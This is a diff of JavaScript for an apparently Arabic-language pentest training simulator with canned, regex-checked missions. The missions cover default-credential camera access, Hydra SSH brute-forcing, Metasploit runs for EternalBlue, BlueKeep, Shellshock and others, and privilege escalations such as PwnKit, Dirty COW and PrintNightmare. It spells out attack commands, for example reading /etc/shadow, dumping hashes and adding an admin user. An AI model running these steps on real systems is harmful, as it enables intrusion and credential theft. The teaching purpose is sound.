+if(/^nmap /.test(c2)&&/10\.0\.0\.8\b/.test(c2)&&!/\/24/.test(c2)){if(!/-pn/.test(c2)){mOut("Note: Host seems down. If it is really up, but blocking ping probes, try -Pn","er");return}mOut(gf("Nmap scan report for 10.0.0.8\n139/tcp open  netbios-ssn   Samba 4.3.11\n445/tcp open  microsoft-ds  Samba 4.3.11"));mOut("📘 جدار حماية يحجب ping هنا، لكن -Pn يتجاوز ذلك ويفحص المنافذ مباشرة.","nt");return}
+if(/^nmap /.test(c2)&&/10\.0\.0\.12\b/.test(c2)&&!/\/24/.test(c2)){mOut(gf("Nmap scan report for 10.0.0.12\n80/tcp  open http  GoAhead-Webs\n554/tcp open rtsp  IP Camera httpd"));mOut("📘 كاميرات المراقبة كثيراً ما تبقى بإعدادات المصنع الافتراضية — جرّب تسجيل الدخول بكلمة مرور افتراضية.","nt");return}
+if(/^curl /.test(c2)&&/10\.0\.0\.12\/login/.test(c2)&&/admin/.test(c2)){if(!ms.cam){ms.cam=1;ms.bonus=(ms.bonus||0)+10;msv()}mOut(gf("HTTP/1.1 200 OK\n{\"status\":\"authenticated\",\"user\":\"admin\"}"));mOut("📘 كلمة مرور المصنع الافتراضية (admin/admin) لم تُغيَّر — ثغرة إعداد شائعة جداً في أجهزة إنترنت الأشياء (IoT). +10 نقاط","nt");return}
+if(/^curl /.test(c2)&&/10\.0\.0\.12\/snapshot\.jpg/.test(c2)){if(!ms.cam){mOut("HTTP/1.1 401 Unauthorized","er");return}mOut(gf("[+] snapshot.jpg saved (1280x720, simulated)\n[+] يظهر مدخل المكتب الرئيسي"));mOut("📘 كاميرات المراقبة المخترقة شائعة في هجمات التجسس وأيضاً كنقطة انطلاق (pivot) لأجهزة IoT أخرى بنفس الشبكة.","nt");return}
+if(/^hydra /.test(c2)&&/10\.0\.0\.5/.test(c2)&&/ssh/.test(c2)&&/admin/.test(c2)&&ms.s>=1&&ms.s<7&&!ms.li){mOut("[22][ssh] host: 10.0.0.5 login: admin password: password\n1 of 1 target successfully completed");mOut("📘 مسار بديل: Hydra وجد كلمة المرور مباشرة دون الحاجة لـ sqlmap أو john.","nt");ms.s=7;msv();mLoad();return}
+if(ms.li&&MS[ms.s].id=="flag"){if(c=="ls")mOut("flag.txt  notes.txt");else if(c=="cat flag.txt"){mOut(FLAG,"pr");ms.don=true;msv();mLoad()}else if(c=="cat notes.txt")mOut("تذكير: غيّر كلمة مرور admin فوراً.");else mOut("bash: "+c.split(" ")[0]+": command not found","er");return}
+const st=MS[ms.s];
+if(st.test(c2)){mOut(gf(st.out()));if(st.note)mOut("📘 "+st.note,"nt");if(st.id=="login"){ms.aw=true;msv()}else{ms.s++;msv();mLoad()}}
+else{ms.w++;msv();mOut("[محاكاة] الأمر لا يطابق هدف هذه المرحلة. جرّب hint.","er")}}
+$("mcmd").addEventListener("keydown",e=>{if(e.key=="Enter")mRun()});
+$("mgo").onclick=mRun;$("mhb").onclick=()=>{$("mcmd").focus();ms.h++;msv();mOut("💡 "+hintLevel(MS[ms.s].so,ms.h),"in")};$("mcl").onclick=()=>{$("mterm").innerHTML=""};
+function showView(v){["homeView","toolsView","missionView","eternalView","unknownView","corpView","phishView","vpnView","cloudView","wifiView","webappView","irView","blueView","fmView","pcView","fwView","fmwView","femView","cocView","rptView","stegView","qbView","lxView"].forEach(id=>{$(id).style.display=id==v?"grid":"none"});["tabH","tabT","tabM","tabE","tabU","tabC","tabP","tabV","tabL","tabW","tabA","tabI","tabB","tabFM","tabPC","tabFW","tabFMW","tabFEM","tabCOC","tabRPT","tabSTEG","tabQB","tabLX"].forEach(id=>{const e=$(id);if(e)e.className="b"})}
+$("tabH").onclick=()=>{showView("homeView");$("tabH").className="b on";homeLoad()};
+$("tabT").onclick=()=>{showView("toolsView");$("tabT").className="b on"};
+$("tabM").onclick=()=>{showView("missionView");$("tabM").className="b on";mLoad()};
+$("tabE").onclick=()=>{showView("eternalView");$("tabE").className="b on";eLoad()};
+$("tabU").onclick=()=>{showView("unknownView");$("tabU").className="b on";uLoad()};
+$("tabC").onclick=()=>{showView("corpView");$("tabC").className="b on";cLoad()};
+$("tabP").onclick=()=>{showView("phishView");$("tabP").className="b on";phLoad()};
+$("tabV").onclick=()=>{showView("vpnView");$("tabV").className="b on";vpLoad()};
+$("tabL").onclick=()=>{showView("cloudView");$("tabL").className="b on";clLoad()};
+$("tabW").onclick=()=>{showView("wifiView");$("tabW").className="b on";wlLoad()};
+$("tabA").onclick=()=>{showView("webappView");$("tabA").className="b on";waLoad()};
+$("tabI").onclick=()=>{showView("irView");$("tabI").className="b on";irRender()};
+$("promobtn").onclick=()=>{const v=$("promovid");if(v.style.display=="none"){v.style.display="block";v.play()}else{v.pause();v.style.display="none"}};
+
+// ===== Exploit Lab: multiple CVEs (remote + local privesc) =====
+const WLOOT=[["sysinfo","🖥️ معلومات النظام"],["ipconfig","🌐 الشبكة/IP"],["screenshot","📸 لقطة شاشة"],["hashdump","🔑 كلمات المرور"]];
+const LSLOOT=[["whoami","👤 المستخدم الحالي"],["uname -a","🖥️ معلومات النظام"],["cat /etc/passwd","📄 ملف المستخدمين"]];
+const LRLOOT=[["whoami","👤 المستخدم الحالي"],["uname -a","🖥️ معلومات النظام"],["cat /etc/shadow","🔑 كلمات مرور مشفّرة"]];
+function remoteSteps(sc){return [
+{ti:"امسح "+sc.ip+" بحثاً عن ثغرة "+sc.cve,so:sc.scanCmd,re:sc.scanRe,out:sc.scanOut,note:sc.scanNote},
+{ti:"شغّل msfconsole",so:"msfconsole",re:["^msfconsole$"],out:"msf6 >",note:""},
+{ti:"ابحث عن موديول "+sc.searchKw,so:"search "+sc.searchKw,re:["search "+sc.searchKw],out:"0  "+sc.mod+"  "+sc.rank,note:""},
+{ti:"اختر الموديول "+sc.mod,so:"use "+sc.mod,re:["^use "+sc.mod.replace(/\//g,"\\/")+"$"],out:"msf6 exploit("+sc.modShort+") >",note:""},
+{ti:"حدّد الهدف (set RHOSTS "+sc.ip+")",so:"set RHOSTS "+sc.ip,re:["^set rhosts "+sc.ip.replace(/\./g,"\\.")+"$"],out:"RHOSTS => "+sc.ip,note:""},
+{ti:"نفّذ الاستغلال (run أو exploit)",so:"run",re:["^(run|exploit)$"],out:sc.runOut,note:sc.runNote}]}
+function localSteps(sc){return [
+{ti:"تحقق من صلاحياتك الحالية (id)",so:"id",re:["^id$"],out:sc.lowId,note:""},
+{ti:sc.compileTi,so:sc.compileCmd,re:[sc.compileCmd.toLowerCase().replace(/[.*+?^${}()|[\]\\]/g,"\\$&")],out:sc.compileOut,note:sc.compileNote},
+{ti:"نفّذ الاستغلال ("+sc.runCmd+")",so:sc.runCmd,re:["^"+sc.runCmd.toLowerCase().replace(/[.*+?^${}()|[\]\\]/g,"\\$&")+"$"],out:sc.runOut,note:sc.runNote},
+{ti:"تحقّق من صلاحياتك بعد الاستغلال ("+sc.verifyCmd+")",so:sc.verifyCmd,re:["^"+sc.verifyCmd.toLowerCase().replace(/[.*+?^${}()|[\]\\]/g,"\\$&")+"$"],out:sc.verifyOut,note:"🎉 تصعيد صلاحيات ناجح إلى root!"}]}
+const EXP=[
+{key:"ms17010",cve:"MS17-010",title:"EternalBlue",os:"Windows",svc:"SMB",ip:"10.25.25.51",ic:"🖥️",lbl:"Windows Server 2008 R2",kind:"remote",scanCmd:"nmap -p445 --script smb-vuln-ms17-010 10.25.25.51",scanRe:["^nmap ","-p ?445","smb-vuln-ms17-010","10\\.25\\.25\\.51"],scanOut:"445/tcp open microsoft-ds\n| smb-vuln-ms17-010:\n|   VULNERABLE\n|_  Risk factor: HIGH",scanNote:"MS17-010 (EternalBlue): تنفيذ كود عن بعد دون مصادقة عبر SMBv1.",searchKw:"eternalblue",mod:"exploit/windows/smb/ms17_010_eternalblue",modShort:"ms17_010_eternalblue",rank:"great",runOut:"[*] Started reverse TCP handler\n[+] Target is vulnerable\n[*] Sending stage...\n[*] Meterpreter session 1 opened (10.25.25.51)\nmeterpreter >",runNote:"⚡ نجح الاستغلال! صلاحيات SYSTEM كاملة عبر Meterpreter.",ownedTag:"NT AUTHORITY\\SYSTEM",prompt:"meterpreter > ",loot:WLOOT,q:["ما البروتوكول الذي تستغله MS17-010؟",["RDP","SMBv1","HTTP"],1]},
+{key:"bluekeep",cve:"CVE-2019-0708",title:"BlueKeep",os:"Windows",svc:"RDP",ip:"10.25.25.60",ic:"🖥️",lbl:"Windows 7",kind:"remote",scanCmd:"nmap -p3389 --script rdp-vuln-ms19-0708 10.25.25.60",scanRe:["^nmap ","-p ?3389","rdp-vuln-ms19-0708","10\\.25\\.25\\.60"],scanOut:"3389/tcp open ms-wbt-server\n| rdp-vuln-ms19-0708:\n|   VULNERABLE\n|_  Risk factor: CRITICAL",scanNote:"BlueKeep: ثغرة RDP قبل المصادقة، تصيب ويندوز XP حتى 7 وServer 2008.",searchKw:"bluekeep",mod:"exploit/windows/rdp/cve_2019_0708_bluekeep_rce",modShort:"cve_2019_0708_bluekeep_rce",rank:"manual",runOut:"[*] Started reverse TCP handler\n[+] Target appears vulnerable\n[*] Sending stage...\n[*] Meterpreter session 2 opened (10.25.25.60)\nmeterpreter >",runNote:"⚡ تحذير واقعي: فشل الاستغلال قد يسبب شاشة زرقاء (BSOD) — يُستخدم بحذر شديد.",ownedTag:"NT AUTHORITY\\SYSTEM",prompt:"meterpreter > ",loot:WLOOT,q:["ما خطر تطبيق استغلال BlueKeep عملياً؟",["لا يوجد خطر","قد يسبب شاشة زرقاء (BSOD)","يبطئ الشبكة فقط"],1]},
+{key:"smbghost",cve:"CVE-2020-0796",title:"SMBGhost",os:"Windows",svc:"SMBv3",ip:"10.25.25.61",ic:"🖥️",lbl:"Windows 10 / Server 2019",kind:"remote",scanCmd:"nmap -p445 --script smb-vuln-cve2020-0796 10.25.25.61",scanRe:["^nmap ","-p ?445","cve2020-0796","10\\.25\\.25\\.61"],scanOut:"445/tcp open microsoft-ds\n| smb-vuln-cve2020-0796:\n|   VULNERABLE (SMBv3 compression)\n|_  Risk factor: CRITICAL",scanNote:"SMBGhost: خلل ضغط بيانات SMBv3 يتيح تنفيذ كود أو تسريب ذاكرة النواة دون تفاعل المستخدم.",searchKw:"smbghost",mod:"exploit/windows/smb/cve_2020_0796_smbghost",modShort:"cve_2020_0796_smbghost",rank:"average",runOut:"[*] Triggering SMBv3 compression overflow\n[+] Exploit completed\n[*] Meterpreter session 3 opened (10.25.25.61)\nmeterpreter >",runNote:"⚡ أثارت قلقاً كبيراً عام 2020 لعدم حاجتها لأي تفاعل من المستخدم.",ownedTag:"NT AUTHORITY\\SYSTEM",prompt:"meterpreter > ",loot:WLOOT,q:["ما الإصدار المتأثر بثغرة SMBGhost؟",["SMBv1","SMBv2","SMBv3"],2]},
+{key:"ms08067",cve:"MS08-067",title:"MS08-067 Netapi",os:"Windows",svc:"خدمة Server",ip:"10.25.25.62",ic:"🖥️",lbl:"Windows XP / Server 2003",kind:"remote",scanCmd:"nmap -p445 --script smb-vuln-ms08-067 10.25.25.62",scanRe:["^nmap ","-p ?445","smb-vuln-ms08-067","10\\.25\\.25\\.62"],scanOut:"445/tcp open microsoft-ds\n| smb-vuln-ms08-067:\n|   VULNERABLE\n|_  Risk factor: HIGH",scanNote:"MS08-067: ثغرة في خدمة Server (RPC/netapi)، استغلتها دودة Conficker بكثافة.",searchKw:"ms08-067",mod:"exploit/windows/smb/ms08_067_netapi",modShort:"ms08_067_netapi",rank:"great",runOut:"[*] Automatically detecting the target\n[+] Target identified\n[*] Meterpreter session 4 opened (10.25.25.62)\nmeterpreter >",runNote:"⚡ من أشهر الثغرات في تاريخ الاختراق — لا تزال تُدرَّس كمثال كلاسيكي.",ownedTag:"NT AUTHORITY\\SYSTEM",prompt:"meterpreter > ",loot:WLOOT,q:["ما الدودة الشهيرة التي استغلت MS08-067؟",["WannaCry","Conficker","Stuxnet"],1]},
+{key:"shellshock",cve:"CVE-2014-6271",title:"Shellshock",os:"Linux",svc:"Bash/CGI",ip:"10.25.25.70",ic:"🐧",lbl:"Linux Apache (CGI)",kind:"remote",scanCmd:"nikto -h http://10.25.25.70",scanRe:["^nikto ","10\\.25\\.25\\.70"],scanOut:"+ /cgi-bin/status.cgi: potentially vulnerable to Shellshock",scanNote:"Shellshock: ثغرة في Bash تسمح بتنفيذ أوامر عبر متغيرات بيئة مصنوعة (مثل ترويسة HTTP) تصل لسكربت CGI.",searchKw:"shellshock",mod:"exploit/multi/http/apache_mod_cgi_bash",modShort:"apache_mod_cgi_bash",rank:"excellent",runOut:"[*] Command Stager progress - 100%\n[*] Command shell session 5 opened (10.25.25.70)\n$",runNote:"⚡ هنا حصلنا على Command Shell عادي وليس Meterpreter، لأن الموديول يستغل CGI مباشرة.",ownedTag:"www-data shell",prompt:"$ ",loot:LSLOOT,q:["ما الذي يحمل كود الاستغلال في Shellshock؟",["ملف تنفيذي","متغير بيئة (مثل ترويسة HTTP)","منفذ UDP"],1]},
+{key:"pwnkit",cve:"CVE-2021-4034",title:"PwnKit",os:"Linux",svc:"تصعيد صلاحيات محلي",ip:"10.25.25.71",ic:"🐧",lbl:"Linux (شل محدود)",kind:"local",lowId:"uid=1000(user) gid=1000(user) groups=1000(user)",compileTi:"ترجم كود الاستغلال (gcc)",compileCmd:"gcc pwnkit.c -o pwnkit",compileOut:"pwnkit.c -> pwnkit (compiled)",compileNote:"الثغرة في pkexec (polkit) بسبب خطأ في معالجة argv[0]، وهو مثبّت افتراضياً في أغلب توزيعات Linux.",runCmd:"./pwnkit",runOut:"[+] Exploiting CVE-2021-4034 (PwnKit)\n[+] Spawning root shell...\n#",runNote:"",verifyCmd:"id",verifyOut:"uid=0(root) gid=0(root) groups=0(root)",ownedTag:"uid=0(root)",prompt:"# ",loot:LRLOOT,q:["ما البرنامج المصاب بثغرة PwnKit؟",["sudo","pkexec","ssh"],1]},
+{key:"dirtycow",cve:"CVE-2016-5195",title:"Dirty COW",os:"Linux",svc:"تصعيد صلاحيات محلي",ip:"10.25.25.72",ic:"🐧",lbl:"Linux (شل محدود)",kind:"local",lowId:"uid=1000(user) gid=1000(user)",compileTi:"ترجم كود Dirty COW (دعم pthread)",compileCmd:"gcc dirtycow.c -o dirtycow -pthread",compileOut:"dirtycow.c -> dirtycow (compiled)",compileNote:"ثغرة في آلية Copy-On-Write بالنواة تسمح بالكتابة على ملفات للقراءة فقط مثل /etc/passwd.",runCmd:"./dirtycow",runOut:"[*] Racing the kernel...\n[+] /etc/passwd patched\n[+] New root user created: firefart",runNote:"",verifyCmd:"su firefart",verifyOut:"uid=0(root) gid=0(root) groups=0(root)",ownedTag:"uid=0(root)",prompt:"# ",loot:LRLOOT,q:["ماذا يستهدف Dirty COW في النواة؟",["آلية Copy-On-Write","جدار الحماية","بروتوكول SMB"],0]},
+{key:"dirtypipe",cve:"CVE-2022-0847",title:"Dirty Pipe",os:"Linux",svc:"تصعيد صلاحيات محلي",ip:"10.25.25.73",ic:"🐧",lbl:"Linux (شل محدود)",kind:"local",lowId:"uid=1000(user) gid=1000(user)",compileTi:"ترجم كود Dirty Pipe",compileCmd:"gcc dirtypipe.c -o dirtypipe",compileOut:"dirtypipe.c -> dirtypipe (compiled)",compileNote:"ثغرة في آلية pipe بالنواة (منذ 5.8) تسمح بالكتابة التعسفية حتى في ملفات للقراءة فقط.",runCmd:"./dirtypipe /usr/bin/su",runOut:"[*] Overwriting /usr/bin/su via pipe buffer flaw\n[+] Binary patched successfully",runNote:"",verifyCmd:"su",verifyOut:"# id\nuid=0(root) gid=0(root) groups=0(root)",ownedTag:"uid=0(root)",prompt:"# ",loot:LRLOOT,q:["منذ أي إصدار نواة تظهر ثغرة Dirty Pipe؟",["2.6","4.4","5.8"],2]},
+{key:"printnightmare",cve:"CVE-2021-34527",title:"PrintNightmare",os:"Windows",svc:"تصعيد صلاحيات محلي (Print Spooler)",ip:"10.25.25.80",ic:"🖥️",lbl:"Windows 10 (مستخدم عادي)",kind:"local",ownedTag:"Administrator",prompt:"PS C:\\> ",loot:WLOOT,steps:[
+{ti:"تحقق من صلاحياتك الحالية (whoami)",so:"whoami",re:["^whoami$"],out:"corp\\user (standard user)",note:""},
+{ti:"تحقق أن خدمة Print Spooler تعمل (Get-Service Spooler)",so:"Get-Service Spooler",re:["get-service","spooler"],out:"Status   Name      DisplayName\nRunning  Spooler   Print Spooler",note:"خدمة Spooler تعمل غالباً بصلاحيات SYSTEM افتراضياً على كل أجهزة ويندوز تقريباً."},
+{ti:"استغل PrintNightmare لإضافة مستخدم كمسؤول محلي (Invoke-Nightmare)",so:"Invoke-Nightmare -NewUser ntadmin -NewPassword P@ss123!",re:["invoke-nightmare","ntadmin"],out:"[+] Exploiting CVE-2021-34527 via RpcAddPrinterDriver\n[+] Added user ntadmin as local administrator",note:"ثغرة في معالجة تثبيت برامج تشغيل الطابعات تسمح بتنفيذ كود كـSYSTEM دون أي تصحيح لسنوات بعد الإفصاح عنها."},
+{ti:"تحقق من صلاحياتك الجديدة (net user ntadmin)",so:"net user ntadmin",re:["^net user ntadmin$"],out:"Local Group Memberships   *Administrators",note:""}],q:["ما الخدمة التي تستغلها PrintNightmare؟",["Spooler (الطباعة)","DNS","DHCP"],0]},
+{key:"unquotedpath",cve:"Unquoted Service Path",title:"مسار خدمة بلا علامات اقتباس",os:"Windows",svc:"تصعيد صلاحيات محلي",ip:"10.25.25.81",ic:"🖥️",lbl:"Windows Server (مستخدم عادي)",kind:"local",ownedTag:"NT AUTHORITY\\SYSTEM",prompt:"C:\\> ",loot:WLOOT,steps:[
+{ti:"ابحث عن خدمات بمسارات غير محاطة باقتباس (wmic service get name,pathname)",so:"wmic service get name,pathname,startmode",re:["wmic service get","pathname"],out:"AppService  C:\\Program Files\\App Service\\service.exe  Auto",note:"المسار يحتوي مسافة ولا يوجد اقتباس — ويندوز قد يبحث عن C:\\Program.exe أولاً ثم C:\\Program Files\\App.exe."},
+{ti:"ضع ملفاً تنفيذياً باسم يطابق أول جزء قابل للكتابة من المسار",so:"copy evil.exe \"C:\\Program Files\\App.exe\"",re:["^copy ","evil\\.exe","program files\\\\app\\.exe"],out:"1 file(s) copied.",note:""},
+{ti:"أعد تشغيل الخدمة (sc stop/start AppService)",so:"sc stop AppService && sc start AppService",re:["sc stop appservice","sc start appservice"],out:"SERVICE_NAME: AppService\n  STATE: 4  RUNNING",note:"الخدمة شغّلت evil.exe بدل الملف الأصلي، وبما أنها تعمل كـSYSTEM فقد ورث evil.exe نفس الصلاحية."},
+{ti:"تحقق من صلاحياتك (whoami /priv)",so:"whoami /priv",re:["^whoami \\/priv$"],out:"USER INFORMATION\nUser Name: NT AUTHORITY\\SYSTEM",note:""}],q:["لماذا تُستغل مسارات الخدمات غير المقتبسة؟",["لأن ويندوز يجرّب أجزاء المسار كأسماء ملفات منفصلة","لأنها بطيئة","لأنها تستخدم منفذ غير آمن"],0]},
+{key:"juicypotato",cve:"Juicy Potato (SeImpersonate)",title:"Juicy Potato",os:"Windows",svc:"تصعيد صلاحيات محلي (انتحال الهوية)",ip:"10.25.25.82",ic:"🖥️",lbl:"Windows Server (حساب خدمة)",kind:"local",ownedTag:"NT AUTHORITY\\SYSTEM",prompt:"C:\\> ",loot:WLOOT,steps:[
+{ti:"تحقق من صلاحياتك الخاصة (whoami /priv)",so:"whoami /priv",re:["^whoami \\/priv$"],out:"SeImpersonatePrivilege   Enabled",note:"حسابات الخدمة (IIS، SQL...) غالباً تملك هذه الصلاحية افتراضياً — وهي كافية للاستغلال."},
+{ti:"استغل الصلاحية عبر Juicy Potato لتشغيل shell كـSYSTEM",so:"JuicyPotato.exe -l 1337 -p cmd.exe -t *",re:["juicypotato\\.exe","-p cmd\\.exe"],out:"[+] Impersonating NT AUTHORITY\\SYSTEM via CreateProcessWithTokenW\n[+] CreateProcessWithTokenW OK",note:"يسيء استغلال خدمة COM محلية (BITS/NetworkService) لخداع النظام لمنح token بصلاحيات SYSTEM."},
+{ti:"تحقق من صلاحياتك (whoami)",so:"whoami",re:["^whoami$"],out:"nt authority\\system",note:""}],q:["ما الصلاحية التي يستغلها هجوم Juicy Potato؟",["SeDebugPrivilege","SeImpersonatePrivilege","SeBackupPrivilege"],1]}
+];
+EXP.forEach(sc=>{if(!sc.steps)sc.steps=sc.kind=="remote"?remoteSteps(sc):localSteps(sc)});
+const EHDEC=[{ip:"10.25.25.4",ic:"🖥️",lbl:"Windows 7"},{ip:"10.25.25.43",ic:"🐧",lbl:"Linux"},{ip:"10.25.25.42",ic:"🐧",lbl:"Linux"}];
+let cs=0,estate={};try{estate=JSON.parse(localStorage.getItem("kaliEXP")||"{}")}catch(e){}
+const esave=()=>{try{localStorage.setItem("kaliEXP",JSON.stringify(estate))}catch(e){}};
+function curSc(){return EXP[cs]}
+function curSt(){const k=curSc().key;if(!estate[k])estate[k]={s:0,h:0,w:0,got:{}};return estate[k]}
+function eOut(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("eterm").appendChild(d);$("eterm").scrollTop=1e9}
+function eNav(){$("enav").innerHTML="";EXP.forEach((sc,i)=>{const stt=estate[sc.key];const done=stt&&stt.s>=sc.steps.length;const b=document.createElement("button");b.textContent=(done?"✅ ":"")+sc.cve+" — "+sc.title+" ("+sc.os+"/"+sc.svc+")";b.className=(i==cs?"on ":"")+(done?"done":"");b.onclick=()=>{cs=i;eLoad()};$("enav").appendChild(b)})}
+function eHosts(){const sc=curSc(),done=curSt().s>=sc.steps.length;$("ehosts").innerHTML="";EHDEC.forEach(h=>{const d=document.createElement("div");d.className="host";d.innerHTML=h.ic+"<small>"+h.ip+"</small><small>"+h.lbl+"</small>";$("ehosts").appendChild(d)});
+const d=document.createElement("div");d.className="host"+(done?" owned":"");d.innerHTML=sc.ic+"<small>"+sc.ip+"</small><small>"+sc.lbl+"</small><div class='otag'>"+sc.ownedTag+"</div>";$("ehosts").appendChild(d)}
+function eLoot(){const sc=curSc(),stt=curSt();$("eloot").innerHTML="";if(stt.s<sc.steps.length)return;sc.loot.forEach(([k,l])=>{const d=document.createElement("div");d.className="li"+(stt.got[k]?" got":"");d.textContent=(stt.got[k]?"✅ ":"⬜ ")+l;$("eloot").appendChild(d)})}
+function eQuiz(){const sc=curSc(),stt=curSt(),z=$("equiz");z.innerHTML="";const need=sc.loot.length,got=Object.keys(stt.got).length;
+if(got<need){z.innerHTML="";return}
+if(stt.q!==undefined){z.innerHTML="<p class='d'>📝 اختبار قصير: "+(stt.q?"إجابة صحيحة ✅":"إجابة خاطئة ❌")+"</p>";return}
+z.innerHTML="<b>📝 اختبار سريع: "+sc.q[0]+"</b>";sc.q[1].forEach((o,i)=>{const b=document.createElement("button");b.className="o";b.textContent=o;b.onclick=()=>{stt.q=(i==sc.q[2]);esave();eQuiz()};z.appendChild(b)})}
+function eLoad(){const sc=curSc(),stt=curSt();$("etitle").textContent="💥 "+sc.cve+" — "+sc.title+" ("+sc.os+" / "+sc.svc+")";$("edesc").textContent=sc.kind=="local"?"لديك شل منخفض الصلاحيات على "+sc.ip+". صعّد صلاحياتك للحصول على root.":"هدف "+sc.os+" ثغير محمي على "+sc.ip+". نفّذ الاستطلاع ثم استغلّه عبر Metasploit.";
+eNav();eHosts();eLoot();eQuiz();const done=stt.s>=sc.steps.length;$("erep").innerHTML="";
+if(done){const need=sc.loot.length;const got=Object.keys(stt.got).length;$("etk").innerHTML="<b>💉 تم الاستغلال!</b> استخرج المعلومات المتاحة: "+sc.loot.map(l=>l[0]).join(" ، ");
+if(got>=need){$("erep").innerHTML="<b>✅ اكتمل سيناريو "+sc.title+"! النتيجة: "+Math.max(0,100-5*stt.h-5*stt.w)+"/100</b><br><b>ATT&CK:</b> "+(MITRE[sc.key]||"T1210 استغلال خدمة للحركة الجانبية");renderQuiz("eqz","eq",sc.q,stt,esave)}return}
+$("etk").innerHTML="<b>المرحلة "+(stt.s+1)+"/"+sc.steps.length+":</b> "+sc.steps[stt.s].ti}
+function lootOut(sc,k){const d={"whoami":sc.loot==LRLOOT?"root":"www-data","uname -a":"Linux target 5.10.0 x86_64 GNU/Linux","cat /etc/passwd":"root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33::/var/www:/usr/sbin/nologin","cat /etc/shadow":"root:$6$abcd...:18900:0:99999:7:::","sysinfo":"Computer: "+sc.lbl.toUpperCase().replace(/\s/g,"-")+"\nOS: "+sc.lbl+"\nArchitecture: x64","ipconfig":"IPv4 Address: "+sc.ip+"\nMAC: 00:0C:29:AA:BB:CC","screenshot":"📸 Screenshot saved (simulated)","hashdump":"Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::"};return d[k]||""}
+function eRun(){const sc=curSc(),stt=curSt();const raw=$("ecmd").value.trim();if(!raw)return;$("ecmd").value="";recordHistory("ecmd",raw);
+const done=stt.s>=sc.steps.length;eOut((done?sc.prompt:"attacker$ ")+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$("eterm").innerHTML="";return}
+if(c=="hint"){stt.h++;esave();eOut("💡 "+(!done?sc.steps[stt.s].so:"جرّب: "+sc.loot.map(l=>l[0]).join(" / ")),"in");return}
+if(done){const m=sc.loot.find(l=>l[0]==c);if(m){stt.got[c]=1;esave();eOut(lootOut(sc,c));eLoot();eLoad();return}
+eOut("command not found, جرّب: "+sc.loot.map(l=>l[0]).join(" / "),"er");return}
+const stepv=sc.steps[stt.s];
+if(stepv.re.every(p=>new RegExp(p,"i").test(c))){eOut(stepv.out);if(stepv.note)eOut("📘 "+stepv.note,"nt");stt.s++;esave();eLoad();if(stt.s>=sc.steps.length){eHosts();eOut("🚨⚡ تم اختراق "+sc.ip+" بنجاح! الجهاز الآن تحت سيطرتك.","er")}}
+else{stt.w++;esave();eOut("[محاكاة] الأمر لا يطابق هذه المرحلة. جرّب hint.","er");if(stt.w%3==0)eOut("🐧 يبدو أن الأمر يحتاج مراجعة — راجع أساسيات الطرفية في غرفة «تعلّم Linux» من صفحة الغرف.","nt")}}
+$("ecmd").addEventListener("keydown",e=>{if(e.key=="Enter")eRun()});
+$("ego").onclick=eRun;$("ehb").onclick=()=>{$("ecmd").focus();const sc=curSc(),stt=curSt();stt.h++;esave();eOut("💡 "+(stt.s<sc.steps.length?hintLevel(sc.steps[stt.s].so,stt.h):"جرّب: "+sc.loot.map(l=>l[0]).join(" / ")),"in")};$("ecl").onclick=()=>{$("eterm").innerHTML=""};
+
+
+// ===== Unknown Target: blind recon & exploit selection (remote + local privesc) =====
+const UDATA={
+ms17010:{banner:"445/tcp open microsoft-ds Microsoft Windows Server 2008 R2 SP1",terms:["smb","2008","netapi","samba"],decoyMod:"exploit/windows/smb/psexec",decoyRank:"normal",decoyWhy:"يحتاج بيانات اعتماد صحيحة مسبقاً وليس تنفيذاً تلقائياً دون مصادقة."},
+bluekeep:{banner:"3389/tcp open ms-wbt-server Microsoft Terminal Services — Windows 7",terms:["rdp","3389","terminal","windows 7"],decoyMod:"auxiliary/scanner/rdp/rdp_scanner",decoyRank:"normal",decoyWhy:"هذه أداة فحص فقط وليست استغلالاً فعلياً للثغرة."},
+smbghost:{banner:"445/tcp open microsoft-ds Microsoft Windows 10 1903 (SMBv3 compression)",terms:["smb","smbv3","1903","windows 10"],decoyMod:"exploit/windows/smb/ms17_010_eternalblue",decoyRank:"great",decoyWhy:"يستهدف SMBv1 القديم، بينما هذا الهدف يستخدم SMBv3 — غير متوافق."},
+ms08067:{banner:"445/tcp open microsoft-ds Microsoft Windows Server 2003 SP2",terms:["2003","smb","netapi","server"],decoyMod:"exploit/windows/smb/ms17_010_eternalblue",decoyRank:"great",decoyWhy:"يستهدف SMBv1 في ويندوز أحدث من Vista، غير متوافق مع Server 2003."},
+shellshock:{banner:"80/tcp open http Apache/2.2.15 (CentOS) mod_cgi",terms:["apache","cgi","bash","http"],decoyMod:"exploit/unix/webapp/php_cgi_arg_injection",decoyRank:"good",decoyWhy:"يستهدف ثغرة مختلفة في PHP-CGI، لا علاقة لها بـ Bash هنا."},
+pwnkit:{uname:"Linux target 5.4.0-91-generic #102-Ubuntu SMP x86_64 GNU/Linux",terms:["pkexec","polkit","4034"],cTitle:"0  Polkit pkexec - Local Privilege Escalation (CVE-2021-4034) [pwnkit.c]",decoyCompile:"gcc dirtypipe.c -o dirtypipe",decoyTitle:"1  Linux Kernel 'Dirty Pipe' LPE (CVE-2022-0847) [dirtypipe.c]",decoyWhy:"Dirty Pipe يحتاج نواة 5.8 فأعلى، وهذا النظام على نواة 5.4 — خارج النطاق المصاب."},
+dirtycow:{uname:"Linux target 3.13.0-24-generic #46-Ubuntu SMP x86_64 GNU/Linux",terms:["dirty cow","5195","2016","cow"],cTitle:"0  Linux Kernel 'Dirty COW' LPE (CVE-2016-5195) [dirtycow.c]",decoyCompile:"gcc dirtypipe.c -o dirtypipe",decoyTitle:"1  Linux Kernel 'Dirty Pipe' LPE (CVE-2022-0847) [dirtypipe.c]",decoyWhy:"Dirty Pipe يحتاج نواة 5.8 فأعلى، وهذا النظام على نواة 3.13 القديمة جداً — غير متوافق."},
+dirtypipe:{uname:"Linux target 5.10.0-19-amd64 #1 SMP Debian x86_64 GNU/Linux",terms:["dirty pipe","0847","pipe buffer"],cTitle:"0  Linux Kernel 'Dirty Pipe' LPE (CVE-2022-0847) [dirtypipe.c]",decoyCompile:"gcc dirtycow.c -o dirtycow -pthread",decoyTitle:"1  Linux Kernel 'Dirty COW' LPE (CVE-2016-5195) [dirtycow.c]",decoyWhy:"Dirty COW يُصلح في النواة منذ 4.8.3، وهذا النظام على 5.10 المحدّثة — غير مصاب."}
+};
+const UKEYS_R=["ms17010","bluekeep","smbghost","ms08067","shellshock"];
